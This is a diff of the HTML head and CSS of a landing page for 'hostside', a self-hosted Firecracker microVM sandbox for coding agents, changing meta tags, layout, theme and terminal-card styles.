@@ -1,17 +1,27 @@
 <!DOCTYPE html>
-<html lang="en" data-bg="shards">
+<html lang="en">
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>hostside</title>
-<meta name="description" content="Sandboxes for coding agents, on a host you run. One Firecracker microVM per task; the keys stay on the host.">
+<title>hostside: sandboxes for coding agents, on a host you run</title>
+<meta name="description" content="Self-hosted sandboxes for coding agents. One Firecracker microVM per task, with no network card and no credentials inside: the host holds the keys and decides what each sandbox may do. Linux, open source, alpha.">
+<link rel="canonical" href="https://hostside.dev/">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="hostside">
+<meta property="og:title" content="hostside: sandboxes for coding agents, on a host you run">
+<meta property="og:description" content="Self-hosted sandboxes for coding agents. One Firecracker microVM per task, with no network card and no credentials inside: the host holds the keys and decides what each sandbox may do. Linux, open source, alpha.">
+<meta property="og:url" content="https://hostside.dev/">
+<meta name="twitter:card" content="summary">
 <link rel="icon" href="./favicon.svg" type="image/svg+xml">
 <style>
   @font-face { font-family: "Atkinson Hyperlegible Next"; src: url("fonts/AtkinsonHyperlegibleNext-latin.woff2") format("woff2"); font-weight: 200 800; font-style: normal; font-display: swap; }
   @font-face { font-family: "Atkinson Hyperlegible Mono"; src: url("fonts/AtkinsonHyperlegibleMono-latin.woff2") format("woff2"); font-weight: 200 800; font-style: normal; font-display: swap; }
-  /* layout: an opening cut by the wall, a story that zigzags across the wall, one wide
-     diagram, then plain one-column sections. Host: ground, filled, heavy. Sandbox: paper,
-     outlined, light. Colour only for a channel or a refusal. */
+  /* design invariants (validate changes against these):
+     - The left/right split around the wall is host (left) vs microVM (right).
+     - Left of the wall: hostside CLI terminals, host config (/etc/sb-cap/config.toml), host rules; dark glass, ground, heavy.
+     - Right of the wall: commands executed inside the microVM and sandbox examples; crisp white, red prompt, light.
+     - Nothing typed in a sandbox window runs on the host, and the reverse.
+     - Colour marks channels (drive blue, fetch amber, ask teal) or refusals (crimson), not moods. */
   :root {
     color-scheme: light;
     --paper: #f8f7f2; --ground: #e7e4db; --ink: #24272e; --muted: #5e636d; --rule: #cfccc2;
@@ -20,7 +30,8 @@
     --drive: #2a55c4; --fetch: #7a6200; --ask: #17706a; --no: var(--brand);
     --sans: "Atkinson Hyperlegible Next", system-ui, -apple-system, "Segoe UI", sans-serif;
     --mono: "Atkinson Hyperlegible Mono", ui-monospace, "SF Mono", Menlo, Consolas, monospace;
-    --display: var(--sans); --w-dh: 700; --w-dl: 300; --mark-scale: 1; --h-scale: 1; --mark-ls: -0.045em; --h-ls: -0.022em;
+    --ease: cubic-bezier(.22, 1, .36, 1);
+    --display: var(--sans); --w-dh: 700; --w-dl: 300; --w-mh: 640; --w-ml: 260; --mark-scale: 1; --h-scale: 1; --mark-ls: -0.045em; --h-ls: -0.022em;
     --side-fvs: normal; --mono-fvs: normal; --mono-size: 0.86em; --wall: 5px; --wall-w: 5px;
     --on-ground: var(--ink); --on-ground-muted: var(--muted);
   }
@@ -30,60 +41,57 @@
   :root[data-theme="dark"] { color-scheme: dark; --paper: #17191e; --ground: #23262d; --ink: #e4e4df; --muted: #a2a6af; --rule: #3b3f49; --card: #343842; --on-card: #ecece7; --brand: #dd7352; --drive: #8fb0f5; --fetch: #e2c060; --ask: #5cc9ba; }
 
   * { box-sizing: border-box; }
-  body { margin: 0; background: var(--paper); color: var(--ink); font: 400 17px/1.58 var(--sans); }
+  body { margin: 0; background: var(--paper); color: var(--ink); font: 400 17px/1.52 var(--sans); }
   ::selection { background: var(--brand); color: var(--paper); }
-  [data-wall="ink"] { --wall-c: var(--ink); }
   :focus-visible { outline: 2px solid var(--ink); outline-offset: 3px; }
 
   /* --- the landing page --- */
   .page { position: relative; overflow-x: clip; --g: clamp(14px, 2.2vw, 30px); }
-  .page a { color: inherit; }
+  .page a { color: inherit; transition: color .2s; }
   .page a:hover { color: var(--brand); }
   .page code, .page .mono { font-family: var(--mono); font-size: var(--mono-size); font-variation-settings: var(--mono-fvs); }
-  .page button { font: 600 14.5px/1.2 var(--sans); color: var(--ink); background: var(--paper); border: 1px solid var(--ink); border-radius: 3px; padding: 8px 12px; cursor: pointer; }
+  .page button { font: 600 14.5px/1.2 var(--sans); color: var(--ink); background: var(--paper); border: 1px solid var(--ink); border-radius: 3px; padding: 8px 12px; cursor: pointer; transition: background-color .25s, border-color .25s, color .25s, opacity .25s; }
   .page button[aria-pressed="true"] { background: var(--ink); color: var(--paper); }
   .walled { position: relative; }
-  .walled > .wall { position: absolute; z-index: 1; top: 0; height: 100%; left: calc(50% - var(--wall-w) / 2); width: var(--wall-w); background: var(--wall-c); }
+  .walled > .wall { position: absolute; z-index: 1; top: 0; height: 100%; left: calc(50% - var(--wall-w) / 2); width: var(--wall-w); background: linear-gradient(to bottom, var(--wall-c) 0%, var(--wall-c) calc(100% - 44px), transparent 100%); }
   .pair { display: grid; grid-template-columns: minmax(0, 1fr) minmax(0, 1fr); }
   .pair > * { min-width: 0; padding: 0 calc(var(--g) + var(--wall-w) / 2); }
   .pair > :first-child { text-align: right; justify-self: end; }
   .drive { --c: var(--drive); } .fetch { --c: var(--fetch); } .ask { --c: var(--ask); } .no { --c: var(--no); }
 
-  .open { position: relative; padding-bottom: clamp(110px, 14vw, 180px); }
-  .open::before { content: ""; position: absolute; inset: 0 50% 0 0; background: linear-gradient(to top, transparent, var(--ground) clamp(90px, 12vw, 150px)); }
-  .open > * { position: relative; }
-  /* one large, quiet figure behind the opening, strongest at the top left; data-bg picks it */
-  .open > .bg { position: absolute; z-index: 0; inset: 0 0 -300px 0; pointer-events: none; color: var(--brand); --l: color-mix(in srgb, var(--ink) 13%, transparent);
+  .open { position: relative; padding-bottom: 0; }
+  /* the ground fills the lower left of everything above the line that closes the hero */
+  .sky { position: relative; }
+  .sky::before { content: ""; position: absolute; z-index: -1; inset: 0 50% 0 0; background: linear-gradient(to top, transparent, var(--ground) clamp(90px, 12vw, 150px)); }
+  .open > *, .sky > * { position: relative; }
+  /* one large, quiet figure behind the opening, strongest at the top left */
+  .open > .bg { position: absolute; z-index: 0; inset: 0 0 -300px 0; pointer-events: none; color: var(--brand);
     -webkit-mask-image: radial-gradient(125% 100% at 0 0, #000 10%, transparent 74%); mask-image: radial-gradient(125% 100% at 0 0, #000 10%, transparent 74%); }
-  .bg svg { position: absolute; inset: 0; width: 100%; height: 100%; display: none; }
-  [data-bg="bands"] .bg { background: repeating-linear-gradient(-35deg, color-mix(in srgb, var(--ink) 4.5%, transparent) 0 96px, transparent 96px 236px); }
-  [data-bg="rules"] .bg { background: repeating-linear-gradient(-35deg, var(--l) 0 1px, transparent 1px 46px); }
-  [data-bg="grid"] .bg { background: linear-gradient(var(--l) 1px, transparent 1px) 0 0 / 88px 88px, linear-gradient(to right, var(--l) 1px, transparent 1px) 0 0 / 88px 88px; }
-  [data-bg="bricks"] .b-bricks, [data-bg="contours"] .b-contours, [data-bg="shards"] .b-shards { display: block; }
+  .bg svg { position: absolute; inset: 0; width: 100%; height: 100%; }
   .b-shards polygon { transform-box: view-box; transform-origin: 0 0; animation: unfold 1.6s var(--d, 0s) cubic-bezier(.2, .7, .2, 1) both; }
   @keyframes unfold { from { transform: rotate(-16deg); opacity: 0; } }
   .open > .art { position: absolute; z-index: 0; pointer-events: none; color: var(--ink); top: clamp(70px, 6.5vw, 110px); height: auto; }
   .open > .art.l { left: clamp(-70px, -3.5vw, -20px); top: clamp(90px, 9vw, 150px); width: clamp(200px, 24vw, 410px); -webkit-mask-image: linear-gradient(to right, #000 45%, transparent 98%); mask-image: linear-gradient(to right, #000 45%, transparent 98%); }
-  .open > .art.r { right: 0; width: clamp(270px, 34.5vw, 595px); -webkit-mask-image: linear-gradient(to left, #000 38%, transparent 88%); mask-image: linear-gradient(to left, #000 38%, transparent 88%); }
+  .open > .art.r { right: clamp(-48px, -3vw, -20px); width: clamp(260px, 32vw, 560px); -webkit-mask-image: linear-gradient(to left, #000 38%, transparent 88%); mask-image: linear-gradient(to left, #000 38%, transparent 88%); }
   @media (max-width: 900px) { .open > .art { display: none; } }
-  .top { display: flex; justify-content: space-between; gap: 20px; padding: 18px clamp(16px, 2.4vw, 28px); font-size: 15px; margin-bottom: clamp(48px, 9vw, 130px); }
-  .top .what { margin: 0; max-width: 44%; color: var(--on-ground-muted); }
-  .top nav { display: flex; gap: 22px; }
-  .top nav a { color: var(--muted); text-decoration: none; }
-  .open { --mark-fs: clamp(58px, 13vw, 208px); }
+  .top { display: flex; justify-content: space-between; align-items: baseline; flex-wrap: wrap; gap: 10px 22px; padding: 18px clamp(16px, 2.4vw, 28px); font-size: 15px; margin-bottom: clamp(32px, 5vw, 72px); }
+  .top nav { display: flex; margin-left: auto; gap: 4px 22px; }
+  .top nav a, .top .out { color: var(--muted); text-decoration: none; white-space: nowrap; }
+  .gh { width: 1.05em; height: 1.05em; margin-right: .4em; vertical-align: -.16em; fill: currentColor; }
+  .open { --mark-fs: clamp(70px, 15.6vw, 250px); }
   .mark { z-index: 2; margin: 0; font-family: var(--display); font-size: var(--mark-fs); line-height: 0.95; letter-spacing: var(--mark-ls); }
-  .mark .host { font-weight: var(--w-dh); padding: 0 calc(0.08em + var(--wall-w) / 2) 0 0; color: var(--on-ground); }
-  .mark .side { font-weight: var(--w-dl); padding: 0 0 0 calc(0.08em + var(--wall-w) / 2); font-variation-settings: var(--side-fvs); }
+  .mark .host { font-weight: var(--w-mh); padding: 0 calc(0.08em + var(--wall-w) / 2) 0 0; color: var(--on-ground); }
+  .mark .side { font-weight: var(--w-ml); padding: 0 0 0 calc(0.08em + var(--wall-w) / 2); font-variation-settings: var(--side-fvs); }
   .mark .alpha { display: inline-block; vertical-align: top; margin: clamp(7px, 2vw, 34px) 0 0 clamp(5px, 0.9vw, 14px); padding: 3px 8px 4px; border: 1.5px solid currentColor; color: var(--brand); font: 600 clamp(10px, 1.05vw, 15px)/1 var(--sans); letter-spacing: 0.04em; }
-  .window { --row: 1.72em; z-index: 1; overflow: hidden; margin-top: calc(var(--row) * -1 - var(--mark-fs) * 0.11); font-family: var(--display); font-size: clamp(13px, 1.3vw, 18px); height: calc(var(--row) * 4);
-    -webkit-mask-image: linear-gradient(to bottom, #000 0, #000 46%, rgba(0,0,0,.3) 68%, transparent 97%);
-            mask-image: linear-gradient(to bottom, #000 0, #000 46%, rgba(0,0,0,.3) 68%, transparent 97%); }
+  /* invisible asymmetric 3D cylinder tucked tight under host | side: quick fade above, longer downward tail below */
+  .window { --row: 1.48em; position: relative; z-index: 1; overflow: hidden; margin-top: calc(var(--mark-fs) * -0.09); font-family: var(--display); font-size: clamp(14px, 1.3vw, 18px); height: calc(var(--row) * 2.45); -webkit-mask-image: linear-gradient(to bottom, transparent 0%, #000 13%, #000 46%, rgb(0 0 0 / .64) 72%, rgb(0 0 0 / .22) 90%, transparent 100%); mask-image: linear-gradient(to bottom, transparent 0%, #000 13%, #000 46%, rgb(0 0 0 / .64) 72%, rgb(0 0 0 / .22) 90%, transparent 100%); }
   /* each list is as wide as the word above it (an unseen copy of the word sets the width) and centred under it */
-  .window .col { display: flex; flex-direction: column; width: max-content; padding: 0 calc(var(--mark-fs) * 0.08 + var(--wall-w) / 2) 0 0; }
+  .window .col { position: relative; display: flex; flex-direction: column; width: max-content; padding: 0 calc(var(--mark-fs) * 0.08 + var(--wall-w) / 2) 0 0; }
   .window .col:last-child { justify-self: start; padding: 0 0 0 calc(var(--mark-fs) * 0.08 + var(--wall-w) / 2); }
-  .window .ghost { height: 0; overflow: hidden; visibility: hidden; white-space: nowrap; font-size: var(--mark-fs); line-height: 0; letter-spacing: var(--mark-ls); font-weight: var(--w-dh); }
+  .window .ghost { height: 0; overflow: hidden; visibility: hidden; white-space: nowrap; font-size: var(--mark-fs); line-height: 0; letter-spacing: var(--mark-ls); font-weight: var(--w-mh); }
   .window .col:last-child .ghost { font-weight: var(--w-dl); }
-  .lead { padding-top: 0; margin-top: clamp(14px, 2.4vw, 40px); }
+  .lead { padding-top: 0; margin-top: clamp(14px, 2vw, 32px); margin-bottom: clamp(18px, 2.4vw, 32px); }
+  .lead.pair { align-items: start; }
   .lead .txt { max-width: none; }
   .lead p { max-width: 27em; }
   .lead .hostv p { margin-left: auto; }
@@ -91,99 +99,337 @@
   @media (min-width: 900px) { .lead h2 span { white-space: nowrap; } }
   .lead .hostv h2 { color: var(--on-ground); }
   .lead .hostv p { color: var(--on-ground-muted); }
-  .window ul { list-style: none; margin: 0; padding: var(--row) 0 0; width: 0; min-width: 100%; }
-  .window li { display: flex; justify-content: safe center; height: var(--row); line-height: var(--row); white-space: nowrap; }
+  /* The lead's lines answer the wordmark, a step below it: not a second headline. */
+  .lead.beat h2 { font-size: calc(clamp(22px, 2.35vw, 32px) * var(--h-scale)); margin-bottom: 12px; }
+  .lead.beat p { font-size: clamp(15px, 1.2vw, 17px); }
+  @media (max-width: 700px) { .lead.beat h2 { font-size: 20px; } .lead.beat p { font-size: 14.5px; line-height: 1.45; } }
+  .window ul { list-style: none; margin: calc(var(--row) * -0.78) 0 0; padding: 0; width: 0; min-width: 100%; will-change: transform; }
+  .window li { display: flex; justify-content: safe center; align-items: center; height: var(--row); line-height: var(--row); white-space: nowrap; transform-origin: center center; transition: transform .54s cubic-bezier(.22, 1.1, .34, 1), opacity .48s var(--ease); }
+  .window li.drum-out { transform: perspective(340px) rotateX(56deg) scale(0.84); opacity: 0; }
+  .window li.drum-prev { transform: perspective(340px) rotateX(40deg) scale(0.9); opacity: .28; }
+  .window li.drum-cur { transform: perspective(340px) rotateX(0deg) scale(1); opacity: 1; }
+  .window li.drum-next { transform: perspective(340px) rotateX(-26deg) scale(0.93); opacity: .54; }
+  .window li.drum-tail { transform: perspective(340px) rotateX(-46deg) scale(0.86); opacity: .28; }
+  .window li.drum-far { transform: perspective(340px) rotateX(-60deg) scale(0.8); opacity: 0; }
   .window .col:first-child ul { font-weight: var(--w-dh); color: var(--on-ground); }
   .window .col:last-child ul { font-weight: var(--w-dl); font-variation-settings: var(--side-fvs); }
   .window code { font-size: 0.8em; }
-  .window .narrow { display: none; }
-  @media (max-width: 760px) { .window .wide { display: none; } .window .narrow { display: inline; } }
 
-  /* the story: each beat sits on the side it is about; its line crosses the wall */
-  .story { display: flex; flex-direction: column; gap: clamp(96px, 13vw, 190px); padding: clamp(20px, 4vw, 60px) 0 clamp(120px, 14vw, 210px); }
-  .beat { position: relative; align-items: start; padding-top: 46px; }
+  /* the last thing in the hero: a standout frosted-glass card floating over the wall and opening spikes */
+  .intro-wrap { position: relative; z-index: 3; padding: clamp(8px, 1.4vw, 18px) clamp(16px, 3vw, 32px) clamp(24px, 3vw, 40px); }
+  .intro { position: relative; max-width: 860px; margin: 0 auto; display: flex; flex-direction: column; align-items: center; gap: 18px; padding: clamp(24px, 3vw, 34px) clamp(22px, 4vw, 48px); border: 1.5px solid color-mix(in srgb, var(--ink) 20%, transparent); border-radius: 14px; background: color-mix(in srgb, var(--paper) 78%, transparent); -webkit-backdrop-filter: blur(16px) saturate(1.25); backdrop-filter: blur(16px) saturate(1.25); box-shadow: 0 24px 56px -26px rgb(0 0 0 / .24), inset 0 1px 0 color-mix(in srgb, #ffffff 78%, transparent); text-align: center; }
+  @media (prefers-color-scheme: dark) { :root:not([data-theme="light"]) .intro { background: color-mix(in srgb, var(--ground) 72%, color-mix(in srgb, var(--paper) 14%, transparent)); border-color: color-mix(in srgb, #ffffff 18%, transparent); box-shadow: 0 28px 64px -24px rgb(0 0 0 / .65), inset 0 1px 0 color-mix(in srgb, #ffffff 12%, transparent); } }
+  :root[data-theme="dark"] .intro { background: color-mix(in srgb, var(--ground) 72%, color-mix(in srgb, var(--paper) 14%, transparent)); border-color: color-mix(in srgb, #ffffff 18%, transparent); box-shadow: 0 28px 64px -24px rgb(0 0 0 / .65), inset 0 1px 0 color-mix(in srgb, #ffffff 12%, transparent); }
+  .intro .sub { margin: 0; max-width: 44em; font-size: clamp(17px, 1.45vw, 20px); line-height: 1.45; color: var(--muted); }
+  .intro .sub b { color: var(--ink); font-weight: 700; }
+  .cta { display: flex; flex-wrap: wrap; justify-content: center; gap: 12px; margin: 0; }
+  .page .btn { display: inline-block; transition: background-color .25s var(--ease), border-color .25s var(--ease), color .25s var(--ease), transform .22s var(--ease), box-shadow .22s var(--ease); padding: 11px 20px 12px; border: 1.5px solid var(--ink); border-radius: 3px; background: var(--ink); color: var(--paper); text-decoration: none; font-weight: 700; font-size: 16px; line-height: 1.2; }
+  .page .btn:hover { background: var(--brand); border-color: var(--brand); color: var(--paper); transform: translateY(-1px); box-shadow: 0 8px 20px -12px rgb(0 0 0 / .45); }
+  .page .btn:active { transform: none; box-shadow: none; }
+  .page .btn.ghost { background: var(--paper); color: var(--ink); font-weight: 400; }
+  .page .btn.ghost:hover { background: var(--ink); color: var(--paper); }
+  .sheet > p.src { max-width: none; font: 400 13.5px/1.54 var(--mono); font-variation-settings: var(--mono-fvs); }
+  .intro .wip { margin: -6px 0 0; max-width: none; font-size: 13.5px; line-height: 1.45; color: var(--muted); text-align: center; }
+  .intro .wip .tag { display: inline-block; margin-right: 4px; padding: 1px 6px 2px; border: 1.5px solid currentColor; color: var(--brand); font: 600 11.5px/1.2 var(--sans); vertical-align: 1px; }
+  .intro .wip a { color: inherit; text-decoration: underline; text-underline-offset: 2px; }
+  @media (max-width: 700px) { .intro .wip { text-align: left; } }
+  .meta { margin: 0; font: 400 13.5px/1.45 var(--mono); font-variation-settings: var(--mono-fvs); color: var(--muted); }
+
+  /* the story: jaunty, content-sized asymmetry across the wall; headings keep a clean right-hand spine while
+     terminals and the config box step closer to the wall at different scales */
+  .story { position: relative; --lane-w: 18%; display: flex; flex-direction: column; gap: clamp(56px, 6.6vw, 100px); padding: clamp(36px, 4.8vw, 72px) clamp(16px, 2.6vw, 40px) clamp(88px, 10vw, 144px); }
+  .story > .shard.top-r { top: -320px; right: -4vw; z-index: 0; }
+  .story > .shard.mid-l { top: 44%; left: -4vw; z-index: 0; }
+  .beat { position: relative; z-index: 2; align-items: center; }
+  .story .pair > :not(.lane) { position: relative; z-index: 2; padding: 0; }
+  .story .pair { position: relative; }
+  .story .pair > .eg { text-align: left; }
+  .story .pair > :first-child { margin-right: var(--lane-w); }
+  .story .pair > :nth-child(2) { margin-left: var(--lane-w); }
+  /* per-beat jaunty sizing & wall proximity: sibling widths with subtle +3% / -4% / +4% step offsets */
+  .beat.drive { align-items: start; }
+  .beat.drive > :first-child { margin-right: 12%; }
+  .beat.drive > :nth-child(2) { margin-left: 16%; margin-top: 30px; }
+  .beat.fetch > :first-child { margin-right: 17.5%; }
+  .beat.fetch > :nth-child(2) { margin-left: 16%; margin-top: 14px; }
+  .beat.ask { align-items: end; }
+  .beat.ask > :first-child { margin-right: 11%; }
+  .beat.ask .ask-r { display: flex; flex-direction: column; gap: 24px; align-items: flex-start; margin-left: 16%; width: min(100%, 548px); max-width: none; }
+  .beat.ask .ask-r .txt { max-width: 28em; padding: 0; }
+  .beat.ask .ask-r h2 { margin-bottom: 10px; }
+  /* offset the sandbox terminal inward toward the wall while keeping "It can ask." on the right-hand heading spine */
+  .beat.ask .ask-r .eg { width: min(100%, 540px); margin-left: -20px; }
+  .beat.ask .eg:first-child { --w: 39em; }
+  .beat.ask .exnav { gap: 0 9px; padding: 8px 14px 0; font-size: 12px; }
+  .beat.ask .exnav button { gap: 4px; }
+  .beat.ask .exnav button svg { width: 12px; height: 12px; }
+  .beat:where(.no) > :first-child { margin-right: 14%; }
+  .beat:where(.no) > :nth-child(2) { margin-left: 13%; }
+  .story .beat .txt { padding: 4px 2px; }
   .beat .txt { max-width: 27em; }
-  .beat h2 { margin: 0 0 16px; font-family: var(--display); font-size: calc(clamp(26px, 3.3vw, 44px) * var(--h-scale)); line-height: 1.06; letter-spacing: var(--h-ls); text-wrap: balance; transition: color .7s .1s; }
+  .beat h2 { margin: 0 0 16px; font-family: var(--display); font-size: calc(clamp(26px, 3.3vw, 44px) * var(--h-scale)); line-height: 1.06; letter-spacing: var(--h-ls); text-wrap: balance; transition: color .5s .05s; }
   .beat .hostv h2 { font-weight: var(--w-dh); }
   .beat .sidev h2 { font-weight: var(--w-dl); font-variation-settings: var(--side-fvs); }
   .beat h2 b { font-weight: var(--w-dh); color: var(--c, var(--ink)); }
-  .beat p { margin: 0; font-size: clamp(16px, 1.4vw, 19px); color: var(--muted); transition: color .7s .5s; }
+  .beat p { margin: 0; font-size: clamp(16px, 1.4vw, 19px); color: var(--muted); transition: color .5s .18s; }
   .beat p b, .beat p code { color: var(--ink); }
   .beat p b { font-weight: 700; }
   .beat p b.bad { color: var(--no); }
-  .beat .eg { display: flex; flex-direction: column; gap: 10px; align-items: flex-start; max-width: 25em; font-size: 14.5px; }
-  .beat .pair > .eg:first-child, .beat.pair > .eg:first-child { align-items: flex-end; }
-  .beat .eg .mono { color: var(--ink); overflow-wrap: anywhere; }
-  .beat .eg .box { background: var(--card); color: var(--on-card); padding: 13px 16px 14px; text-align: left; display: flex; flex-direction: column; gap: 6px; }
-  .beat .eg .box b { font-weight: 700; }
-  .beat .eg .box .mono { color: inherit; }
-  .beat .eg .box { width: min(100%, 26em); }
-  .beat .eg .box.hollow { background: var(--paper); color: var(--ink); border: 1.5px solid var(--ink); }
-  .beat .eg .box.hollow > b { font-weight: 300; }
-  .exs { display: flex; flex-direction: column; gap: 14px; }
-  .ex { display: flex; flex-direction: column; gap: 5px; min-width: 0; }
-  .ex .k { opacity: .66; }
-  .ex .m { font-weight: 600; }
-  .ex .d { font-size: 14px; opacity: .88; }
-  .ex .st { display: flex; align-items: center; gap: 8px; font-size: 13px; opacity: .88; }
-  .ex .st.full::before, .ex .st.half::before { content: ""; width: 10px; height: 10px; border: 1.5px solid currentColor; }
-  .ex .st.full::before { background: currentColor; }
-  .ex .st.half::before { background: linear-gradient(to right, currentColor 50%, transparent 50%); }
-  .js .exs { display: grid; }
-  .js .ex { grid-area: 1 / 1; transition: opacity .45s cubic-bezier(.65, 0, .35, 1) .2s, transform .45s cubic-bezier(.65, 0, .35, 1) .2s; }
-  .js .ex:not(.on) { opacity: 0; visibility: hidden; transform: translateY(9px); transition: opacity .3s, transform .3s, visibility 0s .3s; }
-  .js .ex.was { transform: translateY(-9px); }
-  .dots { display: flex; margin: 0 0 -8px -7px; }
-  .page .dots button { all: unset; cursor: pointer; padding: 8px 7px; }
-  .dots button::before { content: ""; display: block; width: 7px; height: 7px; border: 1.5px solid currentColor; }
-  .dots button[aria-pressed="true"]::before { background: currentColor; }
-  .page .dots button:focus-visible { outline: 2px solid currentColor; }
-  .beat .eg .chips { display: flex; flex-wrap: wrap; gap: 6px; font-size: 13px; }
-  .beat .eg .chips span { border: 1px solid color-mix(in srgb, var(--on-card) 55%, transparent); padding: 1px 7px; }
-  .pair > .lane { padding: 0; }
-  .lane { position: absolute; z-index: 2; top: 13px; right: 26%; height: 3px; background: var(--c); transform-origin: right; }
+  /* the example cards are terminals. A host process: dark glass, the prompt in its channel's colour.
+     The VM: white, black type, a red prompt, the machine with nothing to hide. Each example is a tab;
+     the prompt is drawn, not written, so a copy is the command alone; the caption sits outside the window */
+  .beat .eg { display: flex; flex-direction: column; gap: 11px; align-items: flex-start; width: min(100%, var(--w)); max-width: none; font-size: 14.5px; position: relative; --w: 38em; }
+  .beat.fetch .eg { --w: 37.5em; } .beat:where(.no) .eg { --w: 38em; }
+  .beat .eg .lbl { display: inline-flex; align-items: center; gap: 8px; font: 700 15px/1.2 var(--sans); letter-spacing: -0.01em; color: var(--ink); }
+  .beat .eg .lbl .ico { flex: none; width: 16px; height: 16px; color: var(--c, var(--ink)); }
+  .beat .eg .lbl.vm-lbl .ico { color: var(--vm-prompt); }
+  .beat .eg .lbl em { font-style: normal; font-weight: 400; font-size: 13px; color: var(--muted); }
+  .term { position: relative; width: 100%; border-radius: 10px; color: var(--on-card); border: 1px solid color-mix(in srgb, var(--on-card) 16%, transparent); background: color-mix(in srgb, #232730 94%, transparent); -webkit-backdrop-filter: blur(14px) saturate(1.15); backdrop-filter: blur(14px) saturate(1.15); box-shadow: inset 0 1px 0 color-mix(in srgb, var(--on-card) 12%, transparent), 0 18px 40px -24px rgb(0 0 0 / .42); --p: color-mix(in srgb, var(--c) 76%, var(--on-card)); transition: opacity .4s; }
+  @media (prefers-color-scheme: dark) { :root:not([data-theme="light"]) .term:not(.vm) { background: color-mix(in srgb, #262a34 94%, transparent); border-color: color-mix(in srgb, var(--on-card) 18%, transparent); } }
+  :root[data-theme="dark"] .term:not(.vm) { background: color-mix(in srgb, #262a34 94%, transparent); border-color: color-mix(in srgb, var(--on-card) 18%, transparent); }
+  .term.vm { color: var(--vm-fg); background: var(--vm-bg); border: 1.5px solid var(--vm-fg); -webkit-backdrop-filter: none; backdrop-filter: none; box-shadow: 0 14px 32px -26px rgb(0 0 0 / .22); --p: var(--vm-prompt); }
+  .chrome { display: flex; align-items: center; gap: 5px; height: 22px; padding: 0 12px; border-bottom: 1px solid color-mix(in srgb, currentColor 11%, transparent); }
+  .chrome i { width: 6px; height: 6px; border: 1px solid currentColor; border-radius: 50%; opacity: .55; flex: none; }
+  .exs { overflow: hidden; font: 400 14px/1.66 var(--mono); font-variation-settings: var(--mono-fvs); }
+  .exs-track { display: flex; flex-direction: column; gap: 12px; padding: 20px 24px 22px; }
+  .ex { display: flex; flex-direction: column; gap: 3px; min-width: 0; }
+  /* with script, examples sit side-by-side on a horizontal track so switching tabs swipes smoothly like fast cards */
+  .js .flip .exs-track { flex-direction: row; align-items: flex-start; gap: 0; padding: 0; transition: transform .32s var(--ease); will-change: transform; }
+  .js .flip .ex { flex: 0 0 100%; width: 100%; padding: 20px 24px 22px; opacity: .28; transition: opacity .26s var(--ease); }
+  .js .flip .ex.on { opacity: 1; }
+  .out.tbl-out { white-space: pre; font-size: 12.5px; line-height: 1.59; color: color-mix(in srgb, var(--on-card) 74%, transparent); margin-top: 6px; overflow-x: auto; }
+  .out.tbl-out b { color: color-mix(in srgb, var(--on-card) 48%, transparent); font-weight: 600; }
+  .out.ok { color: color-mix(in srgb, var(--on-card) 72%, transparent); font-size: 13px; margin-top: 4px; }
+  .out.ok b { color: #bed95c; font-weight: 700; }
+  .exs.one { min-height: 0; padding: 11px 13px 12px; font-size: 12.2px; line-height: 1.5; }
+  .line { white-space: pre-wrap; overflow-wrap: break-word; }
+  .line::before { content: "\276f"; display: inline-block; width: 1.05em; color: var(--p); font-weight: 700; -webkit-user-select: none; user-select: none; }
+  .line.cont::before { content: ""; }
+  .out { padding-left: 1.05em; margin-top: 2px; }
+  .out .dim { font-weight: 400; color: var(--muted); }
+  .term .bad { color: var(--no); font-weight: 700; }
+  .term.vm .bad { color: var(--vm-prompt); }
+  /* the examples' names, as proportional sans tabs with semantic icons and a sliding underline */
+  .exnav { position: relative; display: flex; flex-wrap: wrap; gap: 0 14px; padding: 8px 18px 0; border-bottom: 1px solid color-mix(in srgb, currentColor 11%, transparent); font: 500 13.5px/1.2 var(--sans); }
+  .page .exnav button { all: unset; box-sizing: border-box; display: inline-flex; align-items: center; gap: 5px; cursor: pointer; color: inherit; opacity: .66; padding: 6px 0 9px; border-bottom: 2px solid transparent; margin-bottom: -1px; transition: color .2s var(--ease), opacity .2s var(--ease); }
+  .page .exnav button svg { width: 13px; height: 13px; flex: none; opacity: .78; transition: opacity .2s var(--ease), color .2s var(--ease); }
+  .page .exnav button:hover { opacity: 1; }
+  .page .exnav button:focus-visible { outline: 2px solid currentColor; outline-offset: 0; }
+  .page .exnav button[aria-pressed="true"] { opacity: 1; font-weight: 700; }
+  .page .exnav button[aria-pressed="true"] svg { opacity: 1; color: var(--tab-c, var(--p)); }
+  .page .exnav button[data-tone="lock"][aria-pressed="true"] { --tab-c: var(--no); }
+  .page .exnav button[data-tone="git"][aria-pressed="true"] { --tab-c: var(--ask); }
+  .page .exnav button[data-tone="ai"][aria-pressed="true"] { --tab-c: var(--drive); }
+  .page .exnav button[data-tone="local"][aria-pressed="true"] { --tab-c: var(--fetch); }
+  .exnav .exbar { position: absolute; left: 0; bottom: -1px; height: 2px; background: var(--p); pointer-events: none; transition: transform .3s var(--ease), width .3s var(--ease), background-color .25s var(--ease); }
+  /* the menu: the gateway's config, clickable and synced with the sandbox; each entry opens to show its
+     pieces (upstream/permissions, scope rule, rate/quota ceiling) */
+  .cfg-bar { display: flex; justify-content: space-between; align-items: baseline; gap: 12px; padding: 10px 18px 9px; border-bottom: 1px solid color-mix(in srgb, currentColor 11%, transparent); font: 400 12px/1.25 var(--mono); font-variation-settings: var(--mono-fvs); }
+  .cfg-bar .cfg-path { color: var(--on-card); opacity: .88; }
+  .cfg-bar .cfg-hint { color: var(--on-card); opacity: .52; white-space: nowrap; }
+  .cfg { display: flex; flex-direction: column; gap: 3px; padding: 12px 16px 16px; font: 400 13px/1.54 var(--mono); font-variation-settings: var(--mono-fvs); }
+  .blk { border-radius: 6px; transition: background-color .25s; }
+  .blk.on { background: color-mix(in srgb, var(--on-card) 5%, transparent); }
+  .page .cfg-hdr { all: unset; box-sizing: border-box; display: flex; align-items: center; gap: 8px; width: 100%; padding: 5px 8px; border-radius: 5px; cursor: pointer; color: inherit; opacity: .68; transition: opacity .25s, background-color .2s; }
+  .page .cfg-hdr:hover { opacity: .95; background: color-mix(in srgb, var(--on-card) 5%, transparent); }
+  .page .cfg-hdr:focus-visible { outline: 2px solid var(--on-card); outline-offset: -1px; opacity: 1; }
+  .blk.on .cfg-hdr { opacity: 1; }
+  .cfg-chev { flex: none; width: 0.9em; font-size: 11px; color: var(--t-sec); transition: transform .25s cubic-bezier(.2, .7, .2, 1); display: inline-block; text-align: center; }
